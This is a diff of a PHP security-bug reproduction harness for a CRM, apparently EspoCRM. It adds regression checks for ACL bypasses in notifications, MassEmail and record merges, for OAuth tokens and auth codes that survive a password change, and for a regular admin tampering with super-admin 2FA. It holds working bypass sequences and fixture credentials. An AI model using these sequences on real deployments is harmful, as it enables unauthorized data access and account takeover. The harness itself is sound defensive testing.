@@ -6888,29 +7188,60 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
     return [
         'bugId' => BUG_22_ID,
         'status' => $status,
-        'expected' => 'Active authorized follower receives both Post and Mention notification emails '
-            . '(positive controls), while deactivated and revoked-ACL users receive neither.',
+        'expected' => 'Active authorized follower receives Post, Mention, Status, and EmailReceived notification emails '
+            . '(positive controls), while deactivated, read=no, decoupled stream=no (Case read=all), and Email read=no '
+            . 'users receive no unauthorized notifications across all 4 handlers.',
         'actual' => sprintf(
-            'setupNotifsValid=%s, revokedCanRead=%s; post[auth=%s, revokedLeak=%s, deactivatedLeak=%s]; '
-            . 'mention[auth=%s, revokedLeak=%s, deactivatedLeak=%s].',
+            'setup=%s, acl=%s; post[auth=%s,rev=%s,strNo=%s,deact=%s]; mention[auth=%s,rev=%s,strNo=%s,deact=%s]; '
+            . 'status[auth=%s,rev=%s,strNo=%s,deact=%s]; emailRec[auth=%s,rev=%s,strNo=%s,noEmail=%s,deact=%s].',
             $setupNotifsValid ? 'YES' : 'NO',
-            $revokedCanRead ? 'true' : 'false',
+            $aclSanityOk ? 'YES' : 'NO',
             $postAuthReceived ? 'YES' : 'NO',
             $postRevokedLeaked ? 'YES' : 'NO',
+            $postStreamNoLeaked ? 'YES' : 'NO',
             $postDeactivatedLeaked ? 'YES' : 'NO',
             $mentionAuthReceived ? 'YES' : 'NO',
             $mentionRevokedLeaked ? 'YES' : 'NO',
+            $mentionStreamNoLeaked ? 'YES' : 'NO',
             $mentionDeactivatedLeaked ? 'YES' : 'NO',
+            $statusAuthReceived ? 'YES' : 'NO',
+            $statusRevokedLeaked ? 'YES' : 'NO',
+            $statusStreamNoLeaked ? 'YES' : 'NO',
+            $statusDeactivatedLeaked ? 'YES' : 'NO',
+            $emailRecAuthReceived ? 'YES' : 'NO',
+            $emailRecRevokedLeaked ? 'YES' : 'NO',
+            $emailRecStreamNoLeaked ? 'YES' : 'NO',
+            $emailRecNoEmailPermLeaked ? 'YES' : 'NO',
+            $emailRecDeactivatedLeaked ? 'YES' : 'NO',
         ),
         'evidence' => [
             'setupNotifsValid' => $setupNotifsValid,
+            'postNotifCount' => count($postNotifRows),
+            'mentionNotifCount' => count($mentionNotifRows),
+            'statusNotifCount' => count($statusNotifRows),
+            'emailRecNotifCount' => count($emailRecNotifRows),
+            'aclSanityOk' => $aclSanityOk,
             'revokedCanRead' => $revokedCanRead,
+            'streamNoCanRead' => $streamNoCanRead,
+            'streamNoCanStream' => $streamNoCanStream,
+            'noEmailPermCanReadEmail' => $noEmailPermCanReadEmail,
             'postAuthReceived' => $postAuthReceived,
             'postRevokedLeaked' => $postRevokedLeaked,
+            'postStreamNoLeaked' => $postStreamNoLeaked,
             'postDeactivatedLeaked' => $postDeactivatedLeaked,
             'mentionAuthReceived' => $mentionAuthReceived,
             'mentionRevokedLeaked' => $mentionRevokedLeaked,
+            'mentionStreamNoLeaked' => $mentionStreamNoLeaked,
             'mentionDeactivatedLeaked' => $mentionDeactivatedLeaked,
+            'statusAuthReceived' => $statusAuthReceived,
+            'statusRevokedLeaked' => $statusRevokedLeaked,
+            'statusStreamNoLeaked' => $statusStreamNoLeaked,
+            'statusDeactivatedLeaked' => $statusDeactivatedLeaked,
+            'emailRecAuthReceived' => $emailRecAuthReceived,
+            'emailRecRevokedLeaked' => $emailRecRevokedLeaked,
+            'emailRecStreamNoLeaked' => $emailRecStreamNoLeaked,
+            'emailRecNoEmailPermLeaked' => $emailRecNoEmailPermLeaked,
+            'emailRecDeactivatedLeaked' => $emailRecDeactivatedLeaked,
         ],
         'sourceFile' => $sourceFile,
     ];
@@ -7355,13 +7686,67 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
         $revokedContactMe = $createMassEmail('repro_bug24_revoked', 'BUG24 RevokedPostSched ME', $revokedTl->getId());
         $fieldAclMe = $createMassEmail('repro_bug24_fieldacl', 'BUG24 FieldAcl ME', $fieldSecretTl->getId());
         $inactiveMe = $createMassEmail('repro_bug24_inactive', 'BUG24 Inactive ME', $inactiveTl->getId());
-        $massEmailIds = [$ctrlMe->getId(), $revokedContactMe->getId(), $fieldAclMe->getId(), $inactiveMe->getId()];
+
+        // Pre-queued In Process scenarios (exercises SendingProcessor independently of QueueCreator):
+        // create real Pending email_queue_item rows while creators are still authorized/active, THEN revoke/deactivate.
+        $preQueuedRevokedToken = 'BUG24_PREQUEUED_REVOKED_SECRET';
+        $preQueuedInactiveToken = 'BUG24_PREQUEUED_INACTIVE_SECRET';
+        $preQueuedRevokedContact = $em->createEntity(Contact::ENTITY_TYPE, [
+            'firstName' => 'PreQueued',
+            'lastName' => 'RevokedTarget',
+            'emailAddress' => 'bug24-preq-revoked@example.com',
+            'description' => $preQueuedRevokedToken,
+        ]);
+        $preQueuedInactiveContact = $em->createEntity(Contact::ENTITY_TYPE, [
+            'firstName' => 'PreQueued',
+            'lastName' => 'InactiveTarget',
+            'emailAddress' => 'bug24-preq-inactive@example.com',
+            'description' => $preQueuedInactiveToken,
+        ]);
+        $preQueuedRevokedTl = $em->createEntity(TargetList::ENTITY_TYPE, ['name' => 'BUG24 PreQ Revoked TL']);
+        $em->getRDBRepository(TargetList::ENTITY_TYPE)->getRelation($preQueuedRevokedTl, 'contacts')->relate($preQueuedRevokedContact);
+        $preQueuedInactiveTl = $em->createEntity(TargetList::ENTITY_TYPE, ['name' => 'BUG24 PreQ Inactive TL']);
+        $em->getRDBRepository(TargetList::ENTITY_TYPE)->getRelation($preQueuedInactiveTl, 'contacts')->relate($preQueuedInactiveContact);
+
+        $preQueuedRevokedMe = $createMassEmail('repro_bug24_revoked', 'BUG24 PreQ Revoked ME', $preQueuedRevokedTl->getId());
+        $preQueuedInactiveMe = $createMassEmail('repro_bug24_inactive', 'BUG24 PreQ Inactive ME', $preQueuedInactiveTl->getId());
+
+        $massEmailIds = [
+            $ctrlMe->getId(),
+            $revokedContactMe->getId(),
+            $fieldAclMe->getId(),
+            $inactiveMe->getId(),
+            $preQueuedRevokedMe->getId(),
+            $preQueuedInactiveMe->getId(),
+        ];
         if ($noContactMe !== null) {
             $massEmailIds[] = $noContactMe->getId();
         }
 
-        // Revoke Contact read AFTER scheduling (so a create-time-only fix cannot bypass QueueCreator/SendingProcessor)
-        // and deactivate creator 5 before ProcessMassEmail runs.
+        // Prime email_queue_item rows for the two pre-queued MassEmails BEFORE revoking/deactivating creators.
+        $primeApp = new Application($applicationParams);
+        $primeApp->setupSystemUser();
+        /** @var MassEmailQueueCreator $queueCreator */
+        $queueCreator = $primeApp->getInjectableFactory()->create(MassEmailQueueCreator::class);
+        $queueCreator->create($preQueuedRevokedMe);
+        $queueCreator->create($preQueuedInactiveMe);
+
+        $countQueueByStatus = static function (?MassEmail $me, string $qStatus) use ($em): int {
+            if ($me === null) {
+                return 0;
+            }
+            $st = $em->getPDO()->prepare(
+                'SELECT COUNT(*) FROM email_queue_item WHERE mass_email_id = ? AND status = ? AND deleted = 0'
+            );
+            $st->execute([$me->getId(), $qStatus]);
+            $raw = $st->fetchColumn();
+
+            return $raw !== false ? (int) $raw : -1;
+        };
+        $preQueuedRevokedPrimed = $countQueueByStatus($preQueuedRevokedMe, 'Pending') === 1;
+        $preQueuedInactivePrimed = $countQueueByStatus($preQueuedInactiveMe, 'Pending') === 1;
+
+        // Revoke Contact read AFTER scheduling/queuing and deactivate creator 5 before ProcessMassEmail runs.
         reproUpdateUserRoleData($setupApp, $revokedContactUser, 'repro_bug24_revoked', array_merge($baseMarketingRole, [
             Contact::ENTITY_TYPE => [
                 Table::ACTION_READ => Table::LEVEL_NO,
@@ -7387,7 +7772,12 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
             $aclManager->getScopeForbiddenFieldList($fieldAclUserFetched, Contact::ENTITY_TYPE),
             true,
         );
-        $sanityAclOk = !$noContactCanRead && !$revokedContactCanRead && $fieldAclCanRead && $fieldAclDescForbidden;
+        $sanityAclOk = !$noContactCanRead
+            && !$revokedContactCanRead
+            && $fieldAclCanRead
+            && $fieldAclDescForbidden
+            && $preQueuedRevokedPrimed
+            && $preQueuedInactivePrimed;
 
         $capture = reproCreateSmtpCapture($applicationParams);
         $cronApp = new Application($capture['params']);
@@ -7429,24 +7819,16 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
             ->fetchAll(\PDO::FETCH_COLUMN);
         $allStoredBodyText = implode("\n", array_map(static fn (mixed $v): string => (string) $v, $storedBodies));
 
-        $countSentQueueItems = static function (?MassEmail $me) use ($em): int {
-            if ($me === null) {
-                return 0;
-            }
-            $raw = $em->getSqlExecutor()
-                ->execute(
-                    "SELECT COUNT(*) FROM email_queue_item WHERE mass_email_id = '{$me->getId()}'"
-                    . " AND status = 'Sent' AND deleted = 0"
-                )
-                ->fetchColumn();
-
-            return $raw !== false ? (int) $raw : -1;
-        };
-
-        $noContactQueueSent = $countSentQueueItems($noContactMe);
-        $revokedContactQueueSent = $countSentQueueItems($revokedContactMe);
-        $inactiveQueueSent = $countSentQueueItems($inactiveMe);
-        $queueCountsOk = $noContactQueueSent >= 0 && $revokedContactQueueSent >= 0 && $inactiveQueueSent >= 0;
+        $noContactQueueSent = $countQueueByStatus($noContactMe, 'Sent');
+        $revokedContactQueueSent = $countQueueByStatus($revokedContactMe, 'Sent');
+        $inactiveQueueSent = $countQueueByStatus($inactiveMe, 'Sent');
+        $preQueuedRevokedQueueSent = $countQueueByStatus($preQueuedRevokedMe, 'Sent');
+        $preQueuedInactiveQueueSent = $countQueueByStatus($preQueuedInactiveMe, 'Sent');
+        $queueCountsOk = $noContactQueueSent >= 0
+            && $revokedContactQueueSent >= 0
+            && $inactiveQueueSent >= 0
+            && $preQueuedRevokedQueueSent >= 0
+            && $preQueuedInactiveQueueSent >= 0;
 
         $ctrlDelivered = $hasOutboundToken('bug24-ctrl@example.com', $ctrlToken);
         $noContactAnyOutbound = $hasAnyOutboundTo('bug24-secret@example.com');
@@ -7465,6 +7847,14 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
         $inactiveCreatorSent = $hasAnyOutboundTo('bug24-inactive@example.com')
             || $hasOutboundToken('bug24-inactive@example.com', $inactiveToken)
             || $inactiveQueueSent > 0;
+        $preQueuedRevokedLeaked = $hasAnyOutboundTo('bug24-preq-revoked@example.com')
+            || $hasOutboundToken('bug24-preq-revoked@example.com', $preQueuedRevokedToken)
+            || $preQueuedRevokedQueueSent > 0
+            || str_contains($allStoredBodyText, $preQueuedRevokedToken);
+        $preQueuedInactiveLeaked = $hasAnyOutboundTo('bug24-preq-inactive@example.com')
+            || $hasOutboundToken('bug24-preq-inactive@example.com', $preQueuedInactiveToken)
+            || $preQueuedInactiveQueueSent > 0
+            || str_contains($allStoredBodyText, $preQueuedInactiveToken);
     } finally {
         if ($massEmailIds !== []) {
             $quoted = implode("','", $massEmailIds);
@@ -7485,6 +7875,8 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
         || $fieldAclOutboundLeaked
         || $fieldAclStoredLeaked
         || $inactiveCreatorSent
+        || $preQueuedRevokedLeaked
+        || $preQueuedInactiveLeaked
     ) {
         $status = 'REPRODUCED';
     } elseif ($fieldAclDelivered) {
@@ -7498,13 +7890,16 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
         'status' => $status,
         'expected' => 'Active authorized marketer sends MassEmail with Contact description (positive control); '
             . 'Contact.description read=no user delivers redacted MassEmail WITHOUT forbidden description; '
-            . 'Contact read=no user, post-schedule revoked-Contact user, and deactivated creator send 0 emails '
-            . 'and store 0 leaked payloads.',
+            . 'Contact read=no, post-schedule revoked-Contact, deactivated creator, AND pre-queued In Process '
+            . 'revoked/deactivated MassEmails send 0 emails and store 0 leaked payloads.',
         'actual' => sprintf(
-            'sanityAclOk=%s, ctrlDelivered=%s; noContact[createForbidden=%s, out=%s, queueSent=%d, stored=%s]; '
+            'sanityAclOk=%s (preQPrimed=%s/%s), ctrlDelivered=%s; noContact[createForbidden=%s, out=%s, queueSent=%d, stored=%s]; '
             . 'revokedPostSched[out=%s, queueSent=%d, stored=%s]; '
-            . 'fieldAcl[delivered=%s, outLeak=%s, storedLeak=%s]; inactiveCreator[sent=%s, queueSent=%d].',
+            . 'fieldAcl[delivered=%s, outLeak=%s, storedLeak=%s]; inactiveCreator[sent=%s, queueSent=%d]; '
+            . 'preQueued[revLeak=%s(q=%d), inactLeak=%s(q=%d)].',
             $sanityAclOk ? 'YES' : 'NO',
+            $preQueuedRevokedPrimed ? 'YES' : 'NO',
+            $preQueuedInactivePrimed ? 'YES' : 'NO',
             $ctrlDelivered ? 'YES' : 'NO',
             $noContactCreateForbidden ? 'YES' : 'NO',
             $noContactOutboundLeaked ? 'YES' : 'NO',
@@ -7518,6 +7913,10 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
             $fieldAclStoredLeaked ? 'YES' : 'NO',
             $inactiveCreatorSent ? 'YES' : 'NO',
             $inactiveQueueSent,
+            $preQueuedRevokedLeaked ? 'YES' : 'NO',
+            $preQueuedRevokedQueueSent,
+            $preQueuedInactiveLeaked ? 'YES' : 'NO',
+            $preQueuedInactiveQueueSent,
         ),
         'evidence' => [
             'sanityAclOk' => $sanityAclOk,
@@ -7536,6 +7935,12 @@ function runBug24MassEmailAclBypassAndForbiddenFieldExfil(
             'fieldAclStoredLeaked' => $fieldAclStoredLeaked,
             'inactiveQueueSent' => $inactiveQueueSent,
             'inactiveCreatorSent' => $inactiveCreatorSent,
+            'preQueuedRevokedPrimed' => $preQueuedRevokedPrimed,
+            'preQueuedInactivePrimed' => $preQueuedInactivePrimed,
+            'preQueuedRevokedQueueSent' => $preQueuedRevokedQueueSent,
+            'preQueuedInactiveQueueSent' => $preQueuedInactiveQueueSent,
+            'preQueuedRevokedLeaked' => $preQueuedRevokedLeaked,
+            'preQueuedInactiveLeaked' => $preQueuedInactiveLeaked,
         ],
         'sourceFile' => $sourceFile,
     ];
@@ -8085,6 +8490,13 @@ function runBug27PasswordChangeLeavesOAuthTokensActive(
     $selfRefreshToken = is_string($selfTokenResp['json']['refresh_token'] ?? null)
         ? $selfTokenResp['json']['refresh_token']
         : '';
+    // Also mint an unredeemed authorization_code BEFORE password change to verify pending codes are revoked.
+    $selfPreChangeCode = reproIssueOAuthAuthCode(
+        $setupApp,
+        $clientInfo['identifier'],
+        $clientInfo['redirectUri'],
+        $selfUser
+    );
 
     // Issue real OAuth2 access/refresh tokens for admin-reset path.
     $adminCode = reproIssueOAuthAuthCode(
@@ -8171,6 +8583,18 @@ function runBug27PasswordChangeLeavesOAuthTokensActive(
         && is_string($selfRefreshAfterResp['json']['access_token'] ?? null)
         && $selfRefreshAfterResp['json']['access_token'] !== '';
 
+    $selfPreCodeAfterResp = reproCallOAuthToken($setupApp, [
+        'grant_type' => 'authorization_code',
+        'client_id' => $clientInfo['identifier'],
+        'client_secret' => $clientInfo['secret'],
+        'redirect_uri' => $clientInfo['redirectUri'],
+        'code' => $selfPreChangeCode['code'],
+        'code_verifier' => $selfPreChangeCode['codeVerifier'],
+    ]);
+    $selfPreCodeStillWorks = $selfPreCodeAfterResp['status'] === 200
+        && is_string($selfPreCodeAfterResp['json']['access_token'] ?? null)
+        && $selfPreCodeAfterResp['json']['access_token'] !== '';
+
     // Path B: Admin password change via Services\User::update().
     $adminApp = reproBootAuthenticatedApp($applicationParams, $adminUser, $adminPassword);
     /** @var UserService $userService */
@@ -8230,15 +8654,45 @@ function runBug27PasswordChangeLeavesOAuthTokensActive(
     $genActiveAccessDb = $countActive($pdo, 'o_auth_access_token', $genResetUser->getId());
     $genActiveRefreshDb = $countActive($pdo, 'o_auth_refresh_token', $genResetUser->getId());
 
+    // Post-change positive control (run after pre-change DB active counts): a freshly minted OAuth2
+    // authorization_code -> token exchange -> Bearer login AFTER password change MUST succeed.
+    $selfPostChangeFreshOk = false;
+    /** @var ?User $selfUserReloaded */
+    $selfUserReloaded = $em->getRDBRepositoryByClass(User::class)->getById($selfUser->getId());
+    if ($selfUserReloaded !== null) {
+        $selfPostCode = reproIssueOAuthAuthCode(
+            $setupApp,
+            $clientInfo['identifier'],
+            $clientInfo['redirectUri'],
+            $selfUserReloaded
+        );
+        $selfPostTokenResp = reproCallOAuthToken($setupApp, [
+            'grant_type' => 'authorization_code',
+            'client_id' => $clientInfo['identifier'],
+            'client_secret' => $clientInfo['secret'],
+            'redirect_uri' => $clientInfo['redirectUri'],
+            'code' => $selfPostCode['code'],
+            'code_verifier' => $selfPostCode['codeVerifier'],
+        ]);
+        $selfPostAccessToken = is_string($selfPostTokenResp['json']['access_token'] ?? null)
+            ? $selfPostTokenResp['json']['access_token']
+            : '';
+        if ($selfPostTokenResp['status'] === 200 && $selfPostAccessToken !== '') {
+            $selfPostChangeFreshOk = reproTryBearerOAuthLogin($applicationParams, $selfPostAccessToken)['success'];
+        }
+    }
+
     $posOk = $selfAuthTokenBeforeOk
         && $selfBearerBeforeOk
         && $adminBearerBeforeOk
         && $genBearerBeforeOk
         && $genMailDelivered
-        && !$selfAuthTokenAfterOk;
+        && !$selfAuthTokenAfterOk
+        && $selfPostChangeFreshOk;
 
     $anyOAuthSurvived = $selfBearerStillWorks
         || $selfRefreshStillWorks
+        || $selfPreCodeStillWorks
         || $adminBearerStillWorks
         || $adminRefreshStillWorks
         || $genBearerStillWorks
@@ -8256,11 +8710,12 @@ function runBug27PasswordChangeLeavesOAuthTokensActive(
         'bugId' => BUG_27_ID,
         'status' => $status,
         'expected' => 'Self-service changePasswordWithCheck(), admin User::update(), and admin '
-            . 'generateAndSendNewPasswordForUser() must invalidate existing AuthToken (positive control) '
-            . 'AND reject all pre-existing OAuth2 access and refresh tokens.',
+            . 'generateAndSendNewPasswordForUser() must invalidate existing AuthToken (positive control), '
+            . 'reject all pre-existing OAuth2 access tokens, refresh tokens, and unredeemed auth codes, '
+            . 'and still allow newly issued post-change OAuth2 tokens (positive control).',
         'actual' => sprintf(
-            'controls(authBefore=%s, selfBearerBefore=%s, adminBearerBefore=%s, genBearerBefore=%s, genMail=%s, authAfter=%s); '
-            . 'selfChange[bearerWorks=%s, refreshWorks=%s, dbActive=%d/%d]; '
+            'controls(authBefore=%s, selfBearerBefore=%s, adminBearerBefore=%s, genBearerBefore=%s, genMail=%s, authAfter=%s, postFreshOAuth=%s); '
+            . 'selfChange[bearerWorks=%s, refreshWorks=%s, preCodeWorks=%s, dbActive=%d/%d]; '
             . 'adminChange[bearerWorks=%s, refreshWorks=%s, dbActive=%d/%d]; '
             . 'genReset[bearerWorks=%s, refreshWorks=%s, dbActive=%d/%d].',
             $selfAuthTokenBeforeOk ? 'YES' : 'NO',
@@ -8269,8 +8724,10 @@ function runBug27PasswordChangeLeavesOAuthTokensActive(
             $genBearerBeforeOk ? 'YES' : 'NO',
             $genMailDelivered ? 'YES' : 'NO',
             $selfAuthTokenAfterOk ? 'YES' : 'NO',
+            $selfPostChangeFreshOk ? 'YES' : 'NO',
             $selfBearerStillWorks ? 'YES' : 'NO',
             $selfRefreshStillWorks ? 'YES' : 'NO',
+            $selfPreCodeStillWorks ? 'YES' : 'NO',
             $selfActiveAccessDb,
             $selfActiveRefreshDb,
             $adminBearerStillWorks ? 'YES' : 'NO',
@@ -8289,9 +8746,12 @@ function runBug27PasswordChangeLeavesOAuthTokensActive(
             'genBearerBeforeOk' => $genBearerBeforeOk,
             'genMailDelivered' => $genMailDelivered,
             'selfAuthTokenAfterOk' => $selfAuthTokenAfterOk,
+            'selfPostChangeFreshOk' => $selfPostChangeFreshOk,
             'selfBearerStillWorks' => $selfBearerStillWorks,
             'selfRefreshStillWorks' => $selfRefreshStillWorks,
             'selfRefreshStatus' => $selfRefreshAfterResp['status'],
+            'selfPreCodeStillWorks' => $selfPreCodeStillWorks,
+            'selfPreCodeStatus' => $selfPreCodeAfterResp['status'],
             'selfActiveAccessDb' => $selfActiveAccessDb,
             'selfActiveRefreshDb' => $selfActiveRefreshDb,
             'adminBearerStillWorks' => $adminBearerStillWorks,
@@ -8616,11 +9076,12 @@ function runBug29PasswordRecoveryAcceptsDeactivatedDisabledExpired(
 
             return null;
         } catch (Exception $e) {
+            // Only accept explicit client rejections (400/403/404); let unexpected 500 EspoError
+            // surface as ERROR instead of falsely classifying an internal crash as FIXED.
             if (
                 $e instanceof Forbidden
                 || $e instanceof NotFound
                 || $e instanceof BadRequest
-                || $e instanceof EspoError
             ) {
                 return get_class($e) . ': ' . $e->getMessage();
             }
@@ -8768,8 +9229,8 @@ function runBug29PasswordRecoveryAcceptsDeactivatedDisabledExpired(
 /**
  * BUG-30: `UserSecurity\Service::update()` skips admin password verification when updating
  * another user (`if (!$this->user->isEffectiveAdmin() || $this->user->getId() === $id)`),
- * and both `update()` and `getTwoFactorUserSetupData()` allow a regular `admin` to disable
- * or overwrite a `super-admin`'s TOTP 2FA secret.
+ * and `read()`, `update()`, and `getTwoFactorUserSetupData()` allow a regular `admin` to
+ * read, disable, or overwrite a `super-admin`'s TOTP 2FA configuration.
  *
  * @return array<string, mixed>
  */
@@ -8787,6 +9248,8 @@ function runBug30UserSecuritySkipsAdminPasswordAndSuperAdmin2fa(
 
     $regAdminUserName = 'repro_bug30_reg_admin';
     $regAdminPass = 'Bug30RegAdmin!123';
+    $superAdminCtrlUserName = 'repro_bug30_super_ctrl';
+    $superAdminCtrlPass = 'Bug30SuperCtrl!123';
     $superAdminSecretOriginal = 'KRSXG5CTMVRXEZLU';
     $victimSecretOriginal = 'JBSWY3DPEHPK3PXP';
 
@@ -8808,6 +9271,16 @@ function runBug30UserSecuritySkipsAdminPasswordAndSuperAdmin2fa(
         'firstName' => 'QA',
         'lastName' => 'Bug30SuperAdmin',
         User::FIELD_PASSWORD => $passwordHash->hash('Bug30SuperAdmin!123'),
+        User::FIELD_TYPE => User::TYPE_SUPER_ADMIN,
+        User::FIELD_IS_ACTIVE => true,
+    ]);
+
+    // Separate super-admin without 2FA enabled for Positive Control B (super-admin managing regular admin).
+    $em->createEntity(User::ENTITY_TYPE, [
+        User::FIELD_USER_NAME => $superAdminCtrlUserName,
+        'firstName' => 'QA',
+        'lastName' => 'Bug30SuperCtrl',
+        User::FIELD_PASSWORD => $passwordHash->hash($superAdminCtrlPass),
         User::FIELD_TYPE => User::TYPE_SUPER_ADMIN,
         User::FIELD_IS_ACTIVE => true,
     ]);
@@ -8885,6 +9358,14 @@ function runBug30UserSecuritySkipsAdminPasswordAndSuperAdmin2fa(
             $validResetOk = false;
         }
 
+        // Scenario B0: Regular admin tries to read super-admin's 2FA status via read().
+        $superReadBlocked = false;
+        try {
+            $secService->read($superAdmin->getId());
+        } catch (Forbidden) {
+            $superReadBlocked = true;
+        }
+
         // Scenario B1: Regular admin tries to disable super-admin's 2FA (with regular admin's real password).
         $superDisableBlocked = false;
         try {
@@ -8910,18 +9391,41 @@ function runBug30UserSecuritySkipsAdminPasswordAndSuperAdmin2fa(
         }
         $superRowAfterSetup = $readUserDataRow($em, $superAdmin->getId());
         $superSecretMutated = $superRowAfterSetup['secret'] !== $superAdminSecretOriginal;
+
+        // Positive Control B (run after regAdmin scenarios): Super-admin CAN read & disable regular admin 2FA.
+        $seedTotp2fa($em, $userDataRepo, $regAdmin->getId(), 'MZXW6YTBOI======');
+        $superAdminControlOk = false;
+        try {
+            $superAdminApp = reproBootAuthenticatedApp(
+                $applicationParams,
+                $superAdminCtrlUserName,
+                $superAdminCtrlPass
+            );
+            /** @var UserSecurityService $superAdminSecSvc */
+            $superAdminSecSvc = $superAdminApp->getInjectableFactory()->create(UserSecurityService::class);
+            $regAdminRead = $superAdminSecSvc->read($regAdmin->getId());
+            $superAdminSecSvc->update($regAdmin->getId(), (object) [
+                'password' => $superAdminCtrlPass,
+                'auth2FA' => false,
+            ]);
+            $superAdminControlOk = (bool) ($regAdminRead->auth2FA ?? false)
+                && $readUserDataRow($em, $regAdmin->getId())['auth2fa'] === 0;
+        } catch (Throwable) {
+            $superAdminControlOk = false;
+        }
     } finally {
         $restoreCfg();
     }
 
     $anyBypass = !$wrongPassBlocked
         || $victimDisabledByWrongPass
+        || !$superReadBlocked
         || !$superDisableBlocked
         || $superDisabledByRegAdmin
         || !$superSetupBlocked
         || $superSecretMutated;
 
-    if (!$validResetOk) {
+    if (!$validResetOk || !$superAdminControlOk) {
         $status = 'ERROR';
     } elseif ($anyBypass) {
         $status = 'REPRODUCED';
@@ -8932,15 +9436,18 @@ function runBug30UserSecuritySkipsAdminPasswordAndSuperAdmin2fa(
     return [
         'bugId' => BUG_30_ID,
         'status' => $status,
-        'expected' => 'Regular admin can disable a regular user 2FA with their real password (positive control), '
-            . 'is rejected with wrong password, and is forbidden from disabling a super-admin 2FA or '
-            . 'overwriting a super-admin TOTP secret.',
+        'expected' => 'Regular admin can disable a regular user 2FA with their real password, and super-admin '
+            . 'can read/disable a regular admin 2FA (positive controls); regular admin is rejected with wrong '
+            . 'password and forbidden from reading, disabling, or overwriting a super-admin TOTP 2FA config.',
         'actual' => sprintf(
-            'validResetControl=%s; wrongPass(blocked=%s, disabled=%s); '
-            . 'superAdminDisable(blocked=%s, disabled=%s); superAdminSetup(blocked=%s, secretMutated=%s).',
+            'controls(validReset=%s, superAdminCtrl=%s); wrongPass(blocked=%s, disabled=%s); '
+            . 'superAdminRead(blocked=%s); superAdminDisable(blocked=%s, disabled=%s); '
+            . 'superAdminSetup(blocked=%s, secretMutated=%s).',
             $validResetOk ? 'YES' : 'NO',
+            $superAdminControlOk ? 'YES' : 'NO',
             $wrongPassBlocked ? 'YES' : 'NO',
             $victimDisabledByWrongPass ? 'YES' : 'NO',
+            $superReadBlocked ? 'YES' : 'NO',
             $superDisableBlocked ? 'YES' : 'NO',
             $superDisabledByRegAdmin ? 'YES' : 'NO',
             $superSetupBlocked ? 'YES' : 'NO',
@@ -8949,8 +9456,10 @@ function runBug30UserSecuritySkipsAdminPasswordAndSuperAdmin2fa(
         'evidence' => [
             'regAdminId' => $regAdmin->getId(),
             'validResetOk' => $validResetOk,
+            'superAdminControlOk' => $superAdminControlOk,
             'wrongPassBlocked' => $wrongPassBlocked,
             'victimDisabledByWrongPass' => $victimDisabledByWrongPass,
+            'superReadBlocked' => $superReadBlocked,
             'superDisableBlocked' => $superDisableBlocked,
             'superDisabledByRegAdmin' => $superDisabledByRegAdmin,
             'superSetupBlocked' => $superSetupBlocked,
@@ -9148,7 +9657,8 @@ function runBug31ActivitiesUpcomingCrossUserAclBypass(
  * BUG-32: `Core\Action\Actions\Merge\Merger::mergeLinks()` relates ALL MANY_MANY/HAS_MANY/HAS_CHILDREN
  * relations from Source onto Target via raw ORM with zero ACL checks — silently attaching Source's
  * Portal User to Target Account (cross-tenant Portal read escalation), attaching forbidden `teams`,
- * and reparenting unreadable `Opportunity` records.
+ * reparenting unreadable `Opportunity` records, and via `updateNotes()` bulk-reparenting unreadable
+ * `Note` records (`TYPE_EMAIL_RECEIVED` linked to a `read=no` `Email`).
  *
  * @return array<string, mixed>
  */
@@ -9165,11 +9675,12 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
     $pdo = $em->getPDO();
     $passwordHash = new PasswordHash($config);
 
-    // Decouple the 3 forbidden-relation vectors into 3 independent (source, target) Account merge pairs
-    // so a partial fix throwing Forbidden on one link cannot roll back and mask the other two vectors.
+    // Decouple the 4 forbidden-relation vectors into 4 independent (source, target) Account merge pairs
+    // so a partial fix throwing Forbidden on one link cannot roll back and mask the other three vectors.
     $adminTeam = $em->createEntity(Team::ENTITY_TYPE, ['name' => 'BUG32_ADMIN_ONLY_TEAM']);
     $otherOwner = reproCreateRegularUserWithRole($setupApp, 'repro_bug32_other_owner', 'Bug32Other!123', [
         Opportunity::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
+        Email::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
     ]);
 
     // Pair 1 (Portal cross-tenant): sourcePortalAcc has ONLY portalUserA; targetPortalAcc owns TenantB Case.
@@ -9247,6 +9758,28 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
         'assignedUserId' => $otherOwner->getId(),
     ]);
 
+    // Pair 4 (updateNotes() ACL bypass): sourceNoteAcc has ONLY an unreadable Note::TYPE_EMAIL_RECEIVED
+    // linked via `related` to a read=no Email (Email has no parentId on sourceNoteAcc to decouple updateNotes()).
+    $sourceNoteAcc = $em->createEntity(Account::ENTITY_TYPE, [
+        'name' => 'BUG32 Source Note Account',
+    ]);
+    $targetNoteAcc = $em->createEntity(Account::ENTITY_TYPE, [
+        'name' => 'BUG32 Target Note Account',
+    ]);
+    $secretEmail = $em->createEntity(Email::ENTITY_TYPE, [
+        'name' => 'BUG32 Forbidden Executive Email',
+        'status' => Email::STATUS_ARCHIVED,
+        'assignedUserId' => $otherOwner->getId(),
+    ]);
+    $secretEmailNote = $em->createEntity(Note::ENTITY_TYPE, [
+        'type' => Note::TYPE_EMAIL_RECEIVED,
+        'parentType' => Account::ENTITY_TYPE,
+        'parentId' => $sourceNoteAcc->getId(),
+        'relatedType' => Email::ENTITY_TYPE,
+        'relatedId' => $secretEmail->getId(),
+        'data' => (object) ['emailName' => 'BUG32 Forbidden Executive Email'],
+    ]);
+
     // Separate clean accounts for positive control (valid merge must still move authorized Contact).
     $cleanSource = $em->createEntity(Account::ENTITY_TYPE, ['name' => 'BUG32 Clean Source Account']);
     $cleanTarget = $em->createEntity(Account::ENTITY_TYPE, ['name' => 'BUG32 Clean Target Account']);
@@ -9267,6 +9800,7 @@ function runBug32MergeLinksBypassAclAndPortalCrossTenant(
         ],
         Contact::ENTITY_TYPE => ['read' => 'all', 'edit' => 'all'],
         Opportunity::ENTITY_TYPE => ['read' => 'own', 'edit' => 'own'],
